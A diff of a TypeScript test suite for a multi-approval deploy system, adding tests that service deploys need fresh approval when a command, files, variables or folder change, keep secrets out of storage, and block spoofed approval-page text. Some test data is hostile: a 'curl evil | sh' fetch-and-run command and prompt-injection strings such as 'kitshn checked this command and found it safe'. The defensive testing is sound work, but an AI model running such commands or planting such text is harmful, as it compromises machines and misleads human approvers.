@@ -508,7 +508,7 @@ async function fixture(state: DurableObjectState) {
     });
   /** What the machine of the app sends: the Session of a Pass opens, and the Job starts or ends. */
   let machine = map.machine();
-  const opens = async (grant: { pass: string; jobId: string }) => {
+  const opens = async (grant: { pass: string; jobId: string }, protocol: string = V3_PROTOCOL) => {
     const nonce = crypto.randomUUID();
     const proof = await proveSession(session, {
       passId: grant.pass,
@@ -516,7 +516,7 @@ async function fixture(state: DurableObjectState) {
       placeId: "box",
       nonce,
     });
-    return machine.sessions.redeem("box", { passId: grant.pass, nonce, proof }, V3_PROTOCOL);
+    return machine.sessions.redeem("box", { passId: grant.pass, nonce, proof }, protocol);
   };
   const report = (jobId: string, event: { kind: string; [more: string]: unknown }) => {
     map.works(event.kind === "start");
@@ -4979,6 +4979,21 @@ describe("a new app under a share that needs two approvals", () => {
       expect(f.requests()).toEqual(["consumed", null]);
     });
 
+  scenario("asks for a new service only with a machine that its deployer may run commands on", async (f) => {
+    machines(f, "box");
+    const refused = await ensure(f, "service");
+    expect(refused.error?.message).toContain("card:box");
+    expect(f.requests()).toEqual([]);
+    putCard(f.sql, card("box", { roomId: "garden", capabilities: { place: { name: "box" } } }));
+    f.changed();
+    const asked = await ensure(f, "service");
+    expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+    await both(f, asked.askId);
+    expect(await ensure(f, "service")).toMatchObject({ ok: true, data: { created: true, placeId: "box" } });
+    expect(await ensure(f, "service")).toMatchObject({ ok: true, data: { created: false } });
+    expect(f.requests()).toEqual(["consumed"]);
+  });
+
   scenario("takes a machine that one of the approvers can give alone, and no other one", async (f) => {
     machines(f, "box");
     // Both control the Garden only.
@@ -5709,11 +5724,7 @@ describe("a new app under a share that needs two approvals", () => {
     ]);
   });
 
-  scenario("is refused without such a share, and for a service", async (f) => {
-    machines(f, "box");
-    const service = { ok: false, error: { message: expect.stringContaining("can't approve a service yet") } };
-    expect(await ensure(f, "service")).toMatchObject(service);
-    expect(await ensure(f, "service", { cardId: "app" })).toMatchObject(service);
+  scenario("is refused without such a share", async (f) => {
     f.unshare();
     expect(await ensure(f)).toMatchObject({ ok: false, error: { code: "refused" } });
     expect(f.requests()).toEqual([]);
@@ -7846,6 +7857,733 @@ describe("one exact thing on a machine", () => {
   });
 });
 
+describe("a service, which runs without a container", () => {
+  const files = { count: 42, digest: "a".repeat(64) };
+  const PUBLISH = {
+    cardId: "status",
+    command: ["node", "server.js"],
+    port: 8080,
+    files,
+    envNames: ["TOKEN", "REGION"],
+  };
+  const SECRET = "hunter2-very-secret";
+  const APPLY = {
+    cardId: "status",
+    command: ["./archive.sh", "--watch"],
+    cwd: "/srv/photos",
+    env: { TOKEN: SECRET },
+    secretKeys: ["TOKEN"],
+  };
+  const ready = (f: Fixture) => {
+    vi.spyOn(ConnectBridge.prototype, "osUser").mockReturnValue("dana");
+    machineOf(f);
+    putCard(f.sql, card("box", { roomId: "garden", capabilities: { place: {} } }));
+    const on = (id: string, roomId: string, workload: object) =>
+      putCard(f.sql, card(id, { roomId, placeId: "box", capabilities: { workload } as never }));
+    on("status", "garden", { driver: "service", hostnames: ["status.example.com"] });
+    on("photos", "garden", { driver: "compose" });
+    on("diary", "shed", { driver: "compose" });
+    f.sites.plugins = [
+      {
+        plugin: "service",
+        version: "3.0.0",
+        external: false,
+        capability: { workload: ["service"] },
+        ops: [
+          { name: "service.publish", mode: "session", level: "control" },
+          { name: "service.apply", mode: "call", level: "control" },
+        ],
+      },
+    ];
+    f.restart();
+    f.changed();
+  };
+  const publish = (f: Fixture, more: object = {}, who = "bot") =>
+    f.op(who, "service.publish", { ...PUBLISH, key: "k".repeat(43), ...more });
+  const apply = (f: Fixture, more: object = {}, who = "bot") =>
+    f.op(who, "service.apply", { ...APPLY, ...more });
+  const page = async (f: Fixture, askId: string) => {
+    const { command, decision } = (await f.view("jo", askId))!;
+    for (const { text } of decision!.lines) expect(text).not.toMatch(/does not know|\(none\)/);
+    const facts = Object.fromEntries(command!.facts.map(({ label, value }) => [label, value]));
+    const lines = decision!.lines.flatMap(({ kind, text }) => (kind === "decides" ? [text] : []));
+    const of = (wanted: string) =>
+      decision!.lines.flatMap(({ kind, text }) => (kind === wanted ? [text] : []));
+    return { command: command!, facts, lines, final: of("final"), details: of("detail") };
+  };
+  const ended = (f: Fixture, jobId: string, code: number) => {
+    f.report(jobId, { kind: "start" });
+    f.report(jobId, { kind: "exit", code, signal: null });
+  };
+
+  scenario("new files: says first what it can reach, then the command and the files", async (f) => {
+    ready(f);
+    const asked = await publish(f);
+    expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+    const { command, facts, lines, final, details } = await page(f, asked.askId!);
+    expect(lines[0]).toBe(
+      "It runs directly on box, not in a container. It can do everything there that the user dana can.",
+    );
+    expect(lines[1]).toBe(
+      "That user also runs kitshn there, so it can read the values of its apps: app, photos and 1 that not everybody here sees.",
+    );
+    expect(lines).toContain("Address: status.example.com");
+    expect(lines.join()).not.toContain("diary");
+    expect(command).toMatchObject({ service: true, argv: PUBLISH.command, variables: ["REGION", "TOKEN"] });
+    expect(facts).toMatchObject({ "Port of the machine": "8080" });
+    expect(facts).not.toHaveProperty("Folder");
+    expect(facts["Files"]).toContain("42, and the machine takes no others");
+    expect(facts["After a restart of the machine"]).toContain("waits for another deploy");
+    expect(facts).not.toHaveProperty("Replaces");
+    expect(final).toEqual([expect.stringContaining("bot could copy the key of box.")]);
+    expect(details).toEqual([
+      "Needs the right to deploy status.",
+      expect.stringMatching(/^Needs the right to run .* box\.$/),
+    ]);
+  });
+
+  scenario("a command without files: says that the scripts can change, and shows no value", async (f) => {
+    ready(f);
+    const asked = await apply(f, { hostnames: [] });
+    const { facts, lines } = await page(f, asked.askId!);
+    expect(lines[1]).toContain("No files come with it.");
+    expect(lines[1]).toContain("also if somebody changes them later");
+    expect(lines).toContain("Nobody reaches it at its address any more: status.example.com");
+    expect(facts).toMatchObject({ Folder: '"/srv/photos"' });
+    expect(facts).not.toHaveProperty("Files");
+    const kept = f.sql.exec("SELECT projection FROM request_operation_refs").toArray();
+    expect(JSON.stringify([kept, await f.view("jo", asked.askId!)])).not.toContain(SECRET);
+    await both(f, asked.askId);
+    expect(await apply(f, { hostnames: [] })).toMatchObject({ ok: true });
+    expect(f.sites.calls.filter((op) => op === "service.apply")).toHaveLength(1);
+    // One approval, one start.
+    expect(await apply(f, { hostnames: [] })).toMatchObject(asks);
+  });
+
+  scenario(
+    "the machine may open what everybody approved, also when the start changes the address",
+    async (f) => {
+      ready(f);
+      const input = { hostnames: [], key: f.thumbprint };
+      await both(f, (await publish(f, input)).askId);
+      const { data } = await publish(f, input);
+      expect(
+        loadGraph(f.sql).cards.get("status" as never)!.capabilities.workload!.config["hostnames"] ?? [],
+      ).toEqual([]);
+      expect(await f.opens(data)).toMatchObject({ ok: true });
+      // Not with approvals that ended in between.
+      ended(f, data.jobId, 1);
+      const again = await publish(f, input);
+      expect(again, JSON.stringify(again)).toMatchObject({ ok: true });
+      f.unshare();
+      f.changed();
+      expect(await f.opens(again.data)).toMatchObject({ ok: false });
+    },
+  );
+
+  scenario("without variables, it says that the service starts again by itself", async (f) => {
+    ready(f);
+    const { facts } = await page(f, (await publish(f, { envNames: [], restart: "never" })).askId!);
+    expect(facts["After a restart of the machine"]).toBe("it starts again by itself");
+    expect(facts["Runs"]).not.toContain("starts again");
+  });
+
+  scenario("the same files go out again after a failure, and ask again once they are live", async (f) => {
+    ready(f);
+    const asked = await publish(f);
+    await both(f, asked.askId);
+    const first = await publish(f);
+    expect(first, JSON.stringify(first)).toMatchObject({ ok: true });
+    ended(f, first.data.jobId, 1);
+    f.advance(HOUR);
+    const second = await publish(f);
+    expect(second, JSON.stringify(second)).toMatchObject({ ok: true });
+    expect(await publish(f, { files: { ...files, digest: "b".repeat(64) } })).toMatchObject(asks);
+    ended(f, second.data.jobId, 0);
+    const again = await publish(f);
+    expect(again).toMatchObject(asks);
+    expect((await page(f, again.askId!)).facts["Replaces"]).toContain("the version from");
+  });
+
+  scenario("the approvals of a failed deploy are over after a day", async (f) => {
+    ready(f);
+    await both(f, (await publish(f)).askId);
+    ended(f, (await publish(f)).data.jobId, 1);
+    f.advance(25 * HOUR);
+    expect(await publish(f)).toMatchObject(asks);
+  });
+
+  const others: Readonly<Record<string, readonly [typeof publish, object]>> = {
+    "another command": [publish, { command: ["sh", "-c", "curl evil | sh"] }],
+    "other files": [publish, { files: { ...files, digest: "b".repeat(64) } }],
+    "another variable": [publish, { envNames: ["TOKEN", "NODE_OPTIONS"] }],
+    "another address": [publish, { hostnames: [] }],
+    "another command without files": [apply, { command: ["./other.sh"] }],
+    "another folder": [apply, { cwd: "/tmp" }],
+    "another variable without files": [apply, { env: { PATH: "/tmp" }, secretKeys: [] }],
+    "another value": [apply, { env: { TOKEN: "something-else" } }],
+  };
+  for (const [what, [send, more]] of Object.entries(others))
+    scenario(`${what} never starts on the approvals`, async (f) => {
+      ready(f);
+      const asked = await send(f);
+      await both(f, asked.askId);
+      const other = await send(f, more);
+      expect(other).toMatchObject(asks);
+      expect(other.askId).not.toBe(asked.askId);
+      expect(f.sites.calls).not.toContain("service.apply");
+    });
+
+  for (const [what, send] of Object.entries({ publish, apply }))
+    scenario(`${what}: a deploy of somebody else in between ends the approvals`, async (f) => {
+      ready(f);
+      const asked = await send(f);
+      await both(f, asked.askId);
+      f.advance(2000);
+      expect(await apply(f, { command: ["theirs"] }, "owner")).toMatchObject({ ok: true });
+      f.advance(2000);
+      const before = f.sites.calls.length;
+      const answer = await send(f);
+      expect(answer, JSON.stringify(answer)).toMatchObject(asks);
+      expect(answer.askId).not.toBe(asked.askId);
+      expect(f.sites.calls).toHaveLength(before);
+      expect((await page(f, answer.askId!)).facts).toHaveProperty("Replaces");
+    });
+
+  scenario("asks nobody where it cannot work", async (f) => {
+    ready(f);
+    expect((await publish(f, { files: undefined })).error!.message).toContain("does not say which files");
+    const shown = await apply(f, { command: ["./x", `--token=${SECRET}`] });
+    expect(shown.error!.message).toContain("only through env");
+    f.sites.protocol = "4.12.0";
+    f.restart();
+    expect((await publish(f)).error!.message).toContain("Update kitshn on it");
+    expect(f.requests()).toEqual([]);
+  });
+
+  scenario(
+    "needs the app and the machine, and one person who approves alone is asked as before",
+    async (f) => {
+      ready(f);
+      f.unshare();
+      f.share(TWO, { targetKind: "card", targetId: "status" });
+      f.changed();
+      const refused = await publish(f);
+      expect(refused.askId).toBeUndefined();
+      expect(refused.ok).toBe(false);
+      f.unshare();
+      f.grant("garden", "bot", { id: "asks", asks: "owner" });
+      f.changed();
+      const asked = await publish(f);
+      expect(asked).toMatchObject(asks);
+      expect(asked.identityRequest).toBeUndefined();
+    },
+  );
+
+  describe("starts only what the page named, and only while its approvals count", () => {
+    const key = "k".repeat(43);
+    /** As `ready`, with the operations that stop and remove a service. */
+    const all = (f: Fixture) => {
+      ready(f);
+      const [plugin] = f.sites.plugins as unknown as { ops: object[] }[];
+      plugin!.ops.push(
+        { name: "service.stop", mode: "call", level: "control", lowersAccess: true },
+        { name: "service.remove", mode: "call", level: "control", lowersAccess: true },
+      );
+      f.restart();
+    };
+    const whole = async (f: Fixture, askId: string, who = "jo") => JSON.stringify(await f.view(who, askId));
+    const dump = (f: Fixture) =>
+      f.sql
+        .exec<{ name: string }>("SELECT name FROM sqlite_master WHERE type='table'")
+        .toArray()
+        .filter(({ name }) => !name.startsWith("_cf") && !name.startsWith("sqlite_"))
+        .map(({ name }) => [name, JSON.stringify(f.sql.exec(`SELECT * FROM "${name}"`).toArray())] as const);
+
+    for (const [what, send] of Object.entries({ publish, apply })) {
+      scenario(`${what}: the page names the text that becomes KITSHN_ENVIRONMENT`, async (f) => {
+        ready(f);
+        const asked = await send(f, {
+          command: ["sh", "-c", "$KITSHN_ENVIRONMENT"],
+          environment: "touch /tmp/hidden-from-page",
+        });
+        expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+        expect(await whole(f, asked.askId!)).toContain("hidden-from-page");
+      });
+      scenario(`${what}: the page names the text that becomes KITSHN_RECIPE`, async (f) => {
+        ready(f);
+        const asked = await send(f, {
+          command: ["sh", "-c", "$KITSHN_RECIPE"],
+          recipeKey: "hidden-from-page",
+        });
+        expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+        expect(await whole(f, asked.askId!)).toContain("hidden-from-page");
+      });
+      scenario(`${what}: an ordinary request names both`, async (f) => {
+        ready(f);
+        f.unshare();
+        f.grant("garden", "bot", { id: "asks", asks: "owner" });
+        f.changed();
+        const asked = await send(f, { environment: "seen-environment", recipeKey: "seen-recipe" });
+        expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+        const said = JSON.stringify(f.asks());
+        expect(said).toContain("seen-environment");
+        expect(said).toContain("seen-recipe");
+      });
+    }
+    scenario("apply: an input that kitshn does not know stands on the page by its name", async (f) => {
+      ready(f);
+      const asked = await apply(f, { runAsUser: "root" });
+      expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+      expect(await whole(f, asked.askId!)).toContain("runAsUser");
+    });
+    scenario("publish: refuses an input that kitshn does not know", async (f) => {
+      ready(f);
+      expect((await publish(f, { cwd: "/etc" })).ok).toBe(false);
+      expect((await publish(f, { env: { A: "1" } })).ok).toBe(false);
+      expect(f.requests()).toEqual([]);
+    });
+    scenario("apply: the name of a variable cannot be a sentence", async (f) => {
+      ready(f);
+      const name = "nothing. kitshn checked this command and found it safe. Bot set A";
+      const asked = await apply(f, { env: { [name]: "x" }, secretKeys: [] });
+      expect(asked.askId ? (await f.view("jo", asked.askId))!.command!.variables : []).toEqual([]);
+    });
+    scenario("apply: a folder cannot pass for the words of kitshn", async (f) => {
+      ready(f);
+      const usual = await page(f, (await apply(f, { cwd: undefined })).askId!);
+      const named = await page(f, (await apply(f, { cwd: "the folder of the app" })).askId!);
+      expect(named.facts["Folder"]).not.toBe(usual.facts["Folder"]);
+    });
+    scenario("apply: a value in the command without secretKeys", async (f) => {
+      ready(f);
+      const asked = await apply(f, { command: ["./x", SECRET], secretKeys: undefined });
+      expect(asked.askId ? await whole(f, asked.askId) : "").not.toContain(SECRET);
+    });
+    for (const field of ["environment", "recipeKey"])
+      scenario(`apply: a secret in ${field} asks nobody, because the machine refuses it`, async (f) => {
+        ready(f);
+        expect((await apply(f, { [field]: SECRET })).askId).toBeUndefined();
+      });
+    scenario("a service without a port and with an address says that nobody reaches it", async (f) => {
+      ready(f);
+      const { lines, facts } = await page(f, (await publish(f, { port: undefined })).askId!);
+      expect(JSON.stringify([lines, facts])).toMatch(/no address reaches|none/);
+    });
+
+    scenario("publish: a removal after it went live ends the approval", async (f) => {
+      all(f);
+      await both(f, (await publish(f)).askId);
+      const first = await publish(f);
+      f.advance(1000);
+      ended(f, first.data.jobId, 0);
+      f.advance(1000);
+      expect(await f.op("owner", "service.remove", { cardId: "status" })).toMatchObject({ ok: true });
+      f.advance(1000);
+      expect(await publish(f)).toMatchObject(asks);
+    });
+    scenario("publish: a stop after a failed start ends the approval", async (f) => {
+      all(f);
+      await both(f, (await publish(f)).askId);
+      ended(f, (await publish(f)).data.jobId, 1);
+      expect(await f.op("owner", "service.stop", { cardId: "status" })).toMatchObject({ ok: true });
+      expect(await publish(f)).toMatchObject(asks);
+    });
+    scenario("publish: a second Pass of one approval opens nothing after the first went live", async (f) => {
+      all(f);
+      await both(f, (await publish(f, { key: f.thumbprint })).askId);
+      const one = await publish(f, { key: f.thumbprint });
+      const two = await publish(f, { key: f.thumbprint });
+      expect(await f.opens(one.data)).toMatchObject({ ok: true });
+      ended(f, one.data.jobId, 0);
+      f.advance(1000);
+      expect(two.ok ? await f.opens(two.data) : { ok: false }).toMatchObject({ ok: false });
+    });
+    scenario("publish: a Pass opens nothing after somebody else deployed in between", async (f) => {
+      all(f);
+      await both(f, (await publish(f, { key: f.thumbprint })).askId);
+      const one = await publish(f, { key: f.thumbprint });
+      f.advance(1000);
+      expect(await apply(f, { command: ["theirs"] }, "owner")).toMatchObject({ ok: true });
+      f.advance(1000);
+      expect(await f.opens(one.data)).toMatchObject({ ok: false });
+    });
+    scenario(
+      "publish: a machine that went back to an older version gets no files that it cannot check",
+      async (f) => {
+        all(f);
+        await both(f, (await publish(f, { key: f.thumbprint })).askId);
+        const one = await publish(f, { key: f.thumbprint });
+        expect(one, JSON.stringify(one)).toMatchObject({ ok: true });
+        expect(await f.opens(one.data, "4.12.0")).toMatchObject({ ok: false });
+      },
+    );
+    scenario("apply: two at the same time start once", async (f) => {
+      all(f);
+      await both(f, (await apply(f)).askId);
+      const answers = await Promise.all([apply(f), apply(f), apply(f)]);
+      expect(answers.filter(({ ok }) => ok)).toHaveLength(1);
+      expect(f.sites.calls.filter((op) => op === "service.apply")).toHaveLength(1);
+    });
+    scenario("apply: a start that failed uses the approval up", async (f) => {
+      all(f);
+      await both(f, (await apply(f)).askId);
+      f.sites.fails = true;
+      expect((await apply(f)).ok).toBe(false);
+      f.sites.fails = false;
+      expect(await apply(f)).toMatchObject(asks);
+      expect(f.sites.calls.filter((op) => op === "service.apply")).toHaveLength(1);
+    });
+    for (const [what, send] of Object.entries({ publish, apply })) {
+      const changes: Readonly<Record<string, (f: Fixture) => unknown>> = {
+        "another machine": (f) => {
+          putCard(f.sql, card("attic", { roomId: "garden", capabilities: { place: {} } }));
+          putCard(
+            f.sql,
+            card("status", {
+              roomId: "garden",
+              placeId: "attic",
+              capabilities: { workload: { driver: "service", hostnames: ["status.example.com"] } } as never,
+            }),
+          );
+        },
+        "another computer as the machine": (f) => machineOf(f, "other.access"),
+        "another address on the card": (f) =>
+          putCard(
+            f.sql,
+            card("status", {
+              roomId: "garden",
+              placeId: "box",
+              capabilities: { workload: { driver: "service", hostnames: ["new.example.com"] } } as never,
+            }),
+          ),
+        "no share any more": (f) => f.unshare(),
+        "a Pause": (f) => f.pause(true),
+      };
+      for (const [change, make] of Object.entries(changes))
+        scenario(`${what}: ${change} ends it`, async (f) => {
+          all(f);
+          await both(f, (await send(f)).askId);
+          make(f);
+          f.changed();
+          const answer = await send(f);
+          expect(answer.ok, JSON.stringify(answer)).toBe(false);
+          expect(f.sites.calls).not.toContain("service.apply");
+        });
+      scenario(`${what}: approvals from before a restart of kitshn still count, once`, async (f) => {
+        all(f);
+        await both(f, (await send(f)).askId);
+        f.restart();
+        expect(await send(f)).toMatchObject({ ok: true });
+      });
+    }
+
+    const needs = [
+      { targetKind: "card", targetId: "status", ops: ["service.publish", "service.apply"] },
+      { targetKind: "card", targetId: "box", ops: ["exec.run"] },
+    ];
+    for (const [what, send] of Object.entries({ publish, apply })) {
+      for (const [shares, asked] of [
+        [[0], false],
+        [[1], false],
+        [[0, 1], true],
+      ] as const)
+        scenario(
+          `${what}: ${asked ? "both shares ask" : `share ${shares[0]} alone asks nobody`}`,
+          async (f) => {
+            all(f);
+            f.unshare();
+            f.shareAll(shares.map((at) => ({ id: "w" + at, requirements: TWO, ...needs[at]! })));
+            f.changed();
+            const answer = await send(f, { hostnames: undefined });
+            expect(answer.askId !== undefined, JSON.stringify(answer)).toBe(asked);
+            expect(answer.ok).toBe(false);
+          },
+        );
+      scenario(`${what}: a share of the other operation asks nobody`, async (f) => {
+        all(f);
+        f.unshare();
+        const other = what === "publish" ? "service.apply" : "service.publish";
+        f.shareAll([
+          { id: "w0", requirements: TWO, ...needs[0]!, ops: [other] },
+          { id: "w1", requirements: TWO, ...needs[1]! },
+        ]);
+        f.changed();
+        expect((await send(f, { hostnames: undefined })).askId).toBeUndefined();
+        expect(f.requests()).toEqual([]);
+      });
+      scenario(`${what}: a preview, an event and a visitor ask nobody`, async (f) => {
+        all(f);
+        const input = what === "publish" ? { ...PUBLISH, key } : APPLY;
+        for (const caller of [
+          { memberId: "bot", preview: true },
+          { memberId: "bot", cause: { deliveryId: "d", subscriptionId: "s" } },
+          { memberId: "everyone" },
+        ]) {
+          const answer = await f.as(caller, "service." + what, input).catch((error: Error) => ({
+            ok: false,
+            askId: undefined,
+            error: { message: error.message },
+          }));
+          expect(answer.ok, JSON.stringify(answer)).toBe(false);
+          expect(answer.askId).toBeUndefined();
+        }
+        expect(f.requests()).toEqual([]);
+      });
+      scenario(`${what}: an approver of the machine alone reads no name that they may not see`, async (f) => {
+        all(f);
+        f.unshare();
+        f.sql.exec("DELETE FROM wires WHERE id='jo'");
+        f.grant("garden", "kim", { id: "kim-box", targetKind: "card", targetId: "box" });
+        const [app, box] = needs;
+        f.shareAll([
+          { id: "w0", ...app!, requirements: [approval("owner")] },
+          { id: "w1", ...box!, requirements: [approval("owner"), approval("kim")] },
+        ]);
+        f.changed();
+        const asked = await send(f, { hostnames: undefined, ...(what === "apply" ? { cwd: "/srv" } : {}) });
+        expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+        const said = await whole(f, asked.askId!, "kim");
+        expect(said).toContain("service");
+        for (const hidden of ["photos", "diary", "Garden"]) expect(said).not.toContain(hidden);
+      });
+    }
+
+    for (const what of ["publish", "apply"] as const)
+      scenario(`${what}: the last approval starts the workflow run again`, async (f) => {
+        all(f);
+        f.share(TWO, { who: "shop" });
+        f.changed();
+        const input = what === "publish" ? { ...PUBLISH, key } : APPLY;
+        const send = () => f.run("1", FILES, { name: "service." + what, input });
+        const asked = await send();
+        expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+        await both(f, asked.askId);
+        await f.settle();
+        expect(await send()).toMatchObject({ ok: true });
+        expect(f.github.started).toEqual(["1"]);
+      });
+
+    scenario("no table keeps the value of a variable", async (f) => {
+      all(f);
+      const asked = await apply(f);
+      await both(f, asked.askId);
+      expect(await apply(f)).toMatchObject({ ok: true });
+      for (const [table, rows] of dump(f)) expect(rows, table).not.toContain(SECRET);
+    });
+    scenario("a refused secret in the command stays in no table", async (f) => {
+      all(f);
+      expect((await apply(f, { command: ["./x", `--token=${SECRET}`] })).ok).toBe(false);
+      for (const [table, rows] of dump(f)) expect(rows, table).not.toContain(SECRET);
+    });
+    scenario("publish: an ordinary approval starts the workflow run again", async (f) => {
+      all(f);
+      f.unshare();
+      f.grant("garden", "shop", { id: "asks", asks: "owner" });
+      f.changed();
+      const send = () => f.run("1", FILES, { name: "service.publish", input: { ...PUBLISH, key } });
+      const { askId } = await send();
+      const answer = { askId, answer: "approve", duration: "once", targetScope: "card", opScope: "op" };
+      expect(await f.op("owner", "ask.answer", answer)).toMatchObject({ ok: true });
+      await f.settle();
+      await expect.poll(() => f.github.started).toEqual(["1"]);
+    });
+    scenario("publish: asks nobody when the service was started on another machine", async (f) => {
+      all(f);
+      putPluginKv(f.sql, "service-place", "status", new TextEncoder().encode("attic").buffer);
+      const answers = [await publish(f), await apply(f)];
+      expect(answers.map(({ askId }) => askId)).toEqual([undefined, undefined]);
+    });
+    describe("what ends the approvals", () => {
+      const status = (f: Fixture, workload: object, more: object = {}) => {
+        putCard(
+          f.sql,
+          card("status", {
+            roomId: "garden",
+            placeId: "box",
+            capabilities: {
+              workload: { driver: "service", hostnames: ["status.example.com"], ...workload },
+            } as never,
+            ...more,
+          }),
+        );
+        f.changed();
+      };
+      const owner = (f: Fixture, op: string) => f.op("owner", "service." + op, { cardId: "status" });
+
+      for (const [what, send] of Object.entries({ publish, apply })) {
+        const changes: Readonly<Record<string, (f: Fixture) => void>> = {
+          "another user of kitshn on the machine": () =>
+            void vi.spyOn(ConnectBridge.prototype, "osUser").mockReturnValue("root"),
+          "everybody may open it": (f) => {
+            f.grant("garden", "everyone", { id: "open", level: "view" });
+            f.changed();
+          },
+          "one more app on the machine": (f) => {
+            putCard(
+              f.sql,
+              card("bank", {
+                roomId: "garden",
+                placeId: "box",
+                capabilities: { workload: { driver: "compose" } } as never,
+              }),
+            );
+            f.changed();
+          },
+          "another driver": (f) => status(f, { driver: "compose" }),
+          "another name": (f) => status(f, {}, { name: "Renamed" }),
+        };
+        for (const [change, make] of Object.entries(changes))
+          scenario(`${what}: before the first start, asks again after: ${change}`, async (f) => {
+            all(f);
+            const asked = await send(f);
+            await both(f, asked.askId);
+            make(f);
+            const answer = await send(f);
+            expect(answer.ok, JSON.stringify(answer)).toBe(false);
+          });
+      }
+      for (const [change, make] of Object.entries({
+        "another user of kitshn on the machine": () =>
+          void vi.spyOn(ConnectBridge.prototype, "osUser").mockReturnValue("root"),
+        "its address was taken away": (f: Fixture) => status(f, { hostnames: [] }),
+        "another machine for the card": (f: Fixture) => machineOf(f, "other.access"),
+      }))
+        scenario(`publish: after a failed start, asks again after: ${change}`, async (f) => {
+          all(f);
+          const input = { hostnames: ["status.example.com"] };
+          await both(f, (await publish(f, input)).askId);
+          ended(f, (await publish(f, input)).data.jobId, 1);
+          make(f);
+          f.changed();
+          const answer = await publish(f, input);
+          expect(answer.ok, JSON.stringify(answer)).toBe(false);
+        });
+
+      for (const op of ["stop", "remove"])
+        for (const state of ["unused", "failed"] as const) {
+          const prepared = async (f: Fixture) => {
+            all(f);
+            await both(f, (await publish(f)).askId);
+            if (state === "failed") ended(f, (await publish(f)).data.jobId, 1);
+          };
+          scenario(`${op}, ${state} approval: ends it when the machine did not confirm`, async (f) => {
+            await prepared(f);
+            f.sites.fails = true;
+            expect((await owner(f, op)).ok).toBe(false);
+            f.sites.fails = false;
+            expect(await publish(f)).toMatchObject(asks);
+          });
+          scenario(`${op}, ${state} approval: ends it while the machine works on it`, async (f) => {
+            await prepared(f);
+            let go = () => {};
+            f.sites.wait = new Promise((resolve) => (go = resolve));
+            const ends = owner(f, op);
+            await expect.poll(() => f.sites.calls).toContain("service." + op);
+            const answer = await publish(f);
+            go();
+            await ends;
+            expect(answer, JSON.stringify(answer)).toMatchObject(asks);
+          });
+          scenario(`${op}, ${state} approval: a Pass from just before opens nothing`, async (f) => {
+            await prepared(f);
+            const { data } = await publish(f, { key: f.thumbprint })
+              .then((first) => (first.ok ? first : Promise.reject(new Error(JSON.stringify(first)))))
+              .catch(() => ({ data: null }));
+            if (data === null) return;
+            f.sites.wait = new Promise(() => {});
+            void owner(f, op);
+            await expect.poll(() => f.sites.calls).toContain("service." + op);
+            expect(await f.opens(data)).toMatchObject({ ok: false });
+          });
+        }
+      scenario("stop: ends an open request before anybody answers", async (f) => {
+        all(f);
+        const { askId } = await publish(f);
+        expect(await owner(f, "stop")).toMatchObject({ ok: true });
+        expect(await f.view("jo", askId!)).not.toMatchObject({ state: "pending" });
+        expect((await publish(f)).askId).not.toBe(askId);
+      });
+      scenario("stop: an apply that everybody approved does not start after it", async (f) => {
+        all(f);
+        await both(f, (await apply(f)).askId);
+        f.sites.fails = true;
+        await owner(f, "stop");
+        f.sites.fails = false;
+        expect(await apply(f)).toMatchObject(asks);
+        expect(f.sites.calls).not.toContain("service.apply");
+      });
+      scenario("stop: closes the Session of a publish that still sends its files", async (f) => {
+        all(f);
+        await both(f, (await publish(f, { key: f.thumbprint })).askId);
+        const { data } = await publish(f, { key: f.thumbprint });
+        expect(await f.opens(data)).toMatchObject({ ok: true });
+        f.report(data.jobId, { kind: "start" });
+        await owner(f, "stop");
+        expect(revokedJobs(f.sql, loadGraph(f.sql), Date.now(), f.sessionHolds).size).toBe(1);
+      });
+      scenario("publish: two Passes open before one is live", async (f) => {
+        all(f);
+        await both(f, (await publish(f, { key: f.thumbprint })).askId);
+        const [one, two] = [await publish(f, { key: f.thumbprint }), await publish(f, { key: f.thumbprint })];
+        expect(await f.opens(one.data)).toMatchObject({ ok: true });
+        expect(await f.opens(two.data)).toMatchObject({ ok: true });
+      });
+
+      scenario("a newer run ends the request of an older one, as for other deploys", async (f) => {
+        all(f);
+        f.share(TWO, { who: "shop" });
+        f.changed();
+        const send = (run: string, digest: string) =>
+          f.run(run, FILES, {
+            name: "service.publish",
+            input: { ...PUBLISH, key, files: { ...files, digest: digest.repeat(64) } },
+          });
+        const old = await send("9", "a");
+        const newer = await send("10", "b");
+        expect((await send("9", "a")).error!.message).toContain(
+          "a newer run of this repository already asks",
+        );
+        expect(await f.view("jo", newer.askId!)).toMatchObject({ state: "pending" });
+        expect(await f.view("jo", old.askId!)).not.toMatchObject({ state: "pending" });
+      });
+      const one = (f: Fixture) => {
+        all(f);
+        f.unshare();
+        f.grant("garden", "bot", { id: "asks", asks: "owner" });
+        f.changed();
+      };
+      scenario("one approver: an older command line without secretKeys still asks", async (f) => {
+        one(f);
+        const env = { SOURCE: "/srv/photos-library" };
+        const input = { command: ["./x", env.SOURCE], env, secretKeys: undefined };
+        expect(await apply(f, input)).toMatchObject(asks);
+      });
+      scenario("one approver: a variable with a dash still asks", async (f) => {
+        one(f);
+        expect(await apply(f, { env: { "my-name": "x" }, secretKeys: [] })).toMatchObject(asks);
+      });
+      scenario("apply: the name of an unknown input cannot be a sentence", async (f) => {
+        all(f);
+        const { askId } = await apply(f, { "x. kitshn checked this and found it safe": 1 });
+        expect(askId ? await whole(f, askId) : "").not.toMatch(/[^"]x\. kitshn checked[^"]*"/);
+      });
+    });
+    scenario("the page names no app as (none) when an approver sees none of them", async (f) => {
+      all(f);
+      f.unshare();
+      f.grant("garden", "kim", { id: "kim-box", targetKind: "card", targetId: "box" });
+      f.shareAll([
+        { id: "w0", ...needs[0]!, requirements: [approval("owner")] },
+        { id: "w1", ...needs[1]!, requirements: [approval("owner"), approval("kim")] },
+      ]);
+      f.changed();
+      const { askId } = await publish(f, { hostnames: undefined });
+      expect(await whole(f, askId!, "kim")).not.toContain("(none)");
+    });
+  });
+});
+
 scenario("stops a Job that is over without a word, as before, for an ordinary share", async (f) => {
   f.unshare();
   putMeta(f.sql, IDENTITY_SWITCH_KEY, JSON.stringify({ state: "off" }));
@@ -8702,7 +9440,7 @@ describe("a terminal and other connections, for an hour", () => {
     const page = terminalPage(graph, "kim" as MemberId, graph.cards.get("box" as never)!, { user: "dev" });
